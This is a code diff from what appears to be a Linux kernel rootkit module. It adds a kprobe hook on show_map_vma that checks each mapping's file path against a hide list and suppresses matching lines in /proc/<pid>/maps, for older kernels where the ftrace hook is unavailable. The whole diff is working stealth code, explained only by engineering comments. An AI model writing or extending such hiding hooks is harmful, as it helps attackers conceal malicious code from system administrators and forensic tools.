@@ -63,7 +63,46 @@ static struct ftrace_hook hooks[] = {
     HOOK("show_numa_map", hooked_show_numa_map, &orig_show_numa_map),
 };
 #else
-static struct ftrace_hook hooks[0];
+/* P6 phase 5: show_map_vma on the kprobe backend (<4.17). C-ABI args:
+ * (struct seq_file *m = di, struct vm_area_struct *vma = si). The
+ * ftrace body needs a PATH_MAX d_path buffer (__getname sleeps), which
+ * is illegal in INT3 context — so the kprobe twin reads the path into
+ * a per-CPU 512-byte buffer (pattern decision needs prefix+basename
+ * only, same reasoning as nch_stat_pcpu_buf in hiding_stat.c). d_path
+ * only reads kernel memory (no pagefault_disable needed); the per-CPU
+ * buffer exists purely to avoid the sleeping __getname allocator in
+ * the preempt-off INT3 context. Decision via
+ * should_hide_path_kern on the truncated path; truncation → fail-open
+ * (print). Hide → NCH_HIDE_ZERO: the retq/ax=0 gadget stops the real
+ * show_map_vma before it prints the line, exactly what the ftrace
+ * tier's early return does. show_numa_map stays ftrace-only (P6
+ * backlog, no battery coverage). */
+#define NCH_MAPS_PATH_BUF 512
+static DEFINE_PER_CPU(char[NCH_MAPS_PATH_BUF], nch_maps_pcpu_buf);
+
+static int hook_show_map_vma_kp(struct pt_regs *regs)
+{
+    struct vm_area_struct *vma = (struct vm_area_struct *)regs->si;
+    struct file *f;
+    char *buf;
+    char *p;
+
+    if (!vma)
+        return 0;
+    f = vma->vm_file;
+    if (!f || !f->f_path.dentry)
+        return 0;
+
+    buf = this_cpu_ptr(nch_maps_pcpu_buf);
+    p = d_path(&f->f_path, buf, NCH_MAPS_PATH_BUF);
+    if (IS_ERR(p))
+        return 0;               /* fail-open: let the line print */
+    return should_hide_path_kern(p) ? NCH_HIDE_ZERO : 0;
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("show_map_vma", hook_show_map_vma_kp, NULL),
+};
 #endif
 
 notrace int hiding_maps_init(void) {
